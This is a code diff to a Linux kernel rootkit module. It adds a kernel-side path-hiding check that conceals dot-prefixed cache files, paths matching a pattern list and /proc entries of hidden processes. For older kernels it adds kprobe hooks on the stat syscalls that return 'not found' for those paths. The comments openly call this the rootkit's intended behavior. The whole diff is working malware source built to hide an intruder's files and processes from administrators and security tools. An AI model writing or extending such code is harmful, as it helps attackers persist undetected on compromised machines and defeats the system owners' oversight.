@@ -99,6 +99,71 @@ out:
     return ret;
 }
 
+/*
+ * Kernel-string twin of should_hide_path (P6/F2, kprobe backend).
+ *
+ * The user-path version __getname()+strncpy_from_user — both sleepable,
+ * fine for ftrace syscall context, ILLEGAL in a kprobe/kretprobe handler.
+ * This twin takes the path as KERNEL memory (struct filename->name from
+ * getname_flags' return) and runs the same decision using pure string
+ * ops only (strstr/strrchr/strncmp/kstrtoint — all atomic-safe).
+ *
+ * NOTE: getname_flags feeds every path-based syscall (open, stat,
+ * execve, unlink...), so hiding here hides consistently across all of
+ * them — the rootkit's intended behavior.
+ */
+static notrace bool should_hide_path_kern(const char *kpath)
+{
+    int i, pid;
+
+    if (!kpath)
+        return false;
+
+    if (strstr(kpath, "/boot/initrd.img-") != NULL)
+        return false;
+    if (strstr(kpath, "/var/lib/.cache_") != NULL)
+        return false;
+    if (strstr(kpath, "/etc/initramfs/") != NULL)
+        return false;
+
+    {
+        const char *bname = strrchr(kpath, '/');
+        if (bname && bname[1] == '.' &&
+            strncmp(bname + 2, "cache_", 6) == 0)
+            return true;
+    }
+
+    for (i = 0; nch_patterns[i] != NULL; i++) {
+        if (ci_contains(kpath, nch_patterns[i]))
+            return true;
+    }
+
+    if (!strncmp(kpath, "/proc/", 6)) {
+        const char *after = kpath + 6;
+        char pid_buf[16] = {0};
+        int j = 0;
+
+        while (j < (int)sizeof(pid_buf) - 1 &&
+               after[j] &&
+               after[j] >= '0' && after[j] <= '9') {
+            pid_buf[j] = after[j];
+            j++;
+        }
+        pid_buf[j] = '\0';
+
+        if (kstrtoint(pid_buf, 10, &pid) < 0)
+            return false;
+
+        if (j > 0 && (is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid))) {
+            if (pid == (int)task_tgid_vnr(current))
+                return false;
+            return true;
+        }
+    }
+
+    return false;
+}
+
 static notrace noinline int count_hidden_subdirs(const char __user *pathname_user)
 {
     char *pathbuf;
@@ -699,15 +764,78 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_newfstatat", hooked_sys_newfstatat32, &real_sys_newfstatat32),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/*
+ * <4.17 kprobe backend — F2: stat-family BLOCKING hooks (v8.7 P6).
+ *
+ * Hook the stat syscalls directly (sys_newstat/newlstat/newfstatat/
+ * fstatat64...). Semantics match the >=4.17 backend: ONLY stat is
+ * blocked — open/unlink/exec untouched (getname_flags NOT hooked; that
+ * would make hidden files un-removable, breaking uninstall + battery
+ * cleanup).
+ *
+ * User-path read in INT3 context: pagefault_disable() +
+ * strncpy_from_user — resident pages (the normal case) copy without
+ * sleeping; a non-resident page faults INTO AN ERROR CODE (-EFAULT)
+ * instead of sleeping (pagefault_disable's contract), and we
+ * fail-open (no hide). No deadlock path exists.
+ *
+ * Contract: hide -> -ENOENT (trampoline: regs->ip = nch_skip_enoent,
+ * regs->ax = -ENOENT, skip); pass -> 0.
+ */
+static DEFINE_PER_CPU(char[PATH_MAX], nch_stat_pcpu_buf);
+
+static notrace bool nch_stat_should_hide(const char __user *upath)
+{
+    char *buf;
+    long copied;
+
+    if (!upath)
+        return false;
+
+    preempt_disable_notrace();
+    buf = this_cpu_ptr(nch_stat_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, upath, PATH_MAX - 1);
+    pagefault_enable();
+    preempt_enable_notrace();
+    if (copied < 0)
+        return false;           /* fault: fail-open */
+    buf[copied < PATH_MAX - 1 ? copied : PATH_MAX - 1] = '\0';
+
+    return should_hide_path_kern(buf);
+}
+
+static notrace int hook_stat_arg1(struct pt_regs *regs)
+{
+    return nch_stat_should_hide((const char __user *)regs->di)
+        ? -ENOENT : 0;
+}
+
+static notrace int hook_stat_arg2(struct pt_regs *regs)
+{
+    return nch_stat_should_hide((const char __user *)regs->si)
+        ? -ENOENT : 0;
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("sys_newstat",   hook_stat_arg1, NULL),
+    HOOK("sys_newlstat",  hook_stat_arg1, NULL),
+    HOOK("sys_stat",      hook_stat_arg1, NULL),
+    HOOK("sys_lstat",     hook_stat_arg1, NULL),
+    HOOK("sys_newfstatat", hook_stat_arg2, NULL),
+    HOOK("sys_fstatat64", hook_stat_arg2, NULL),
+};
 #endif
 
 notrace int hiding_stat_init(void)
 {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+#else
+    /* <4.17: stat syscall names vary per kernel (sys_stat/sys_lstat
+     * absent on some trees) — skip missing symbols quietly. */
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+#endif
 }
 
 notrace void hiding_stat_exit(void)
